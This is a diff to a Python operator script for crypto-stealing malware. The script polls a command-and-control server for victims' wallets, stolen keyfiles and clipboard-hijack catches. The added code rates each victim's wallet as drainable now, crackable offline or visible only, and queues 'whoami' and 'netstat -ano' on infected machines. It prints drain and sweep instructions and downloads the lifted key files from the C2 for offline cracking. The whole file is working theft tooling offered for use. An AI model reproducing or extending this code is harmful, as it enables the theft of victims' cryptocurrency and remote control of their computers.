@@ -89,11 +89,30 @@ def api(path):
     return http(C2 + path) or {}
 
 
+def drainable(vid, keyfiles):
+    """Classify whether a victim's wallet is actually ours to move.
+    DRAINABLE-NOW  = keyfile with no password (MetaMask vault 'crypto', Electrum
+                     plaintext, *key.json) -> we can sign a sweep today.
+    CRACK-ABLE     = an encrypted vault we lifted (MetaMask vault 'data',
+                     wallet.dat, Exodus) -> offline crack, likely if weak pw.
+    VISIBLE-ONLY   = address seen but no keyfile lifted (custodial/market)."""
+    files = (keyfiles or {}).get(vid, {})
+    if not files:
+        return "VISIBLE-ONLY", "no keyfile lifted"
+    names = " ".join(files.keys()).lower()
+    if "key.json" in names or "wallet.json" in names:
+        return "DRAINABLE-NOW", "plaintext key file lifted"
+    if "-vault" in names or "vault" in names or "000003.log" in names or "wallet.dat" in names:
+        return "CRACK-ABLE", "encrypted vault lifted (crack offline)"
+    return "VISIBLE-ONLY", "key material not found in lift"
+
+
 def scan(verbose=True):
     s = load_state()
     victims = api("/api/victims")
     wallets = api("/api/wallets")
-    hit = False
+    keyfiles = api("/api/keyfiles")
+    hits = []
     for vid, w in wallets.items():
         addrs = list(w.get("evm", [])) + list(w.get("btc", []))
         for a in addrs:
@@ -101,24 +120,35 @@ def scan(verbose=True):
                 continue
             s["handled"].append(a)
             chain, bal = balance(a)
-            print("HIT victim=%s wallet=%s chain=%s balance=%.6f" % (vid, a, chain, bal))
-            # queue recon for the victim (so operator sees what's on the box)
-            queue_task(vid, "whoami")
-            queue_task(vid, "netstat -ano")
-            # the intercept URI = the wallet + chain, what the operator points the drain at
+            verdict, why = drainable(vid, keyfiles)
             uri = "%s://%s" % (chain, a)
             s["uri"][vid] = uri
+            s.setdefault("verdict", {})[a] = verdict
             save_state(s)
-            print("   >> INTERCEPT URI for victim %s: %s" % (vid, uri))
-            print("   >> drain with:  cashout sweep --to <runway>  (or vault put money '%s')" % uri)
-            hit = True
+            print("HIT victim=%s wallet=%s chain=%s balance=%.6f" % (vid, a, chain, bal))
+            queue_task(vid, "whoami")
+            queue_task(vid, "netstat -ano")
+            print("   >> DRAINABILITY: %s  (%s)" % (verdict, why))
+            if verdict == "DRAINABLE-NOW":
+                print("   >> TAKE IT: sweep the keyfile now -> vault runway  (cashout sweep --to <vault>)")
+            elif verdict == "CRACK-ABLE":
+                print("   >> grab keyfile: mattevo keyfiles %s   then crack offline, then sweep" % vid)
+            else:
+                print("   >> clipboard clipper is the play: we catch their NEXT send")
+            print("   >> INTERCEPT URI: %s" % uri)
+            hits.append((vid, uri, verdict, bal))
+        # clipboard catches for this victim = money already moving our way
+        for c in (api("/api/clips").get(vid, []) or []):
+            print("CLIP-SWAP victim=%s caught send to %s -> rerouted to runway"
+                  % (vid, (c.get("orig") or "?")[:16]))
+            hits.append((vid, "clip:%s" % c.get("orig"), "CLIPPED", 0))
     save_state(s)
     if verbose:
         n = len(wallets)
         print("scan done: victims=%d wallets=%d handled=%d  %s" % (
-            len(victims) if isinstance(victims, dict) else 0, n, len(s["handled"]),
-            "HIT" if hit else "no new wallets yet"))
-    return hit
+            len(victims) if isinstance(victims, list) else 0, n, len(s["handled"]),
+            ("%d HIT(s)" % len(hits)) if hits else "no new wallets yet"))
+    return bool(hits)
 
 
 def main():
@@ -144,6 +174,22 @@ def main():
         for vid, u in s.get("uri", {}).items():
             print("victim %s -> %s" % (vid, u))
         print("handled wallets: %d" % len(s.get("handled", [])))
+    elif c == "keyfiles":
+        vid = sys.argv[2] if len(sys.argv) > 2 else ""
+        raw = http(C2 + "/api/keyfiles.raw" + ("?id=%s" % vid if vid else "")) or {}
+        import base64
+        out = os.path.join(DATA, "lifted")
+        os.makedirs(out, exist_ok=True)
+        for v, files in raw.items():
+            for name, b64 in files.items():
+                safe = (v + "__" + name).replace("/", "_").replace(":", "_")
+                p = os.path.join(out, safe)
+                try:
+                    open(p, "wb").write(base64.b64decode(b64))
+                    print("wrote %s  (%d bytes)" % (p, os.path.getsize(p)))
+                except Exception as e:
+                    print("skip %s: %s" % (name, e))
+        print("lifted keyfiles -> %s  (crack/decrypt offline, then sweep)" % out)
     elif c == "clear":
         save_state({"handled": [], "uri": {}, "drained": []})
         print("intercept state cleared")
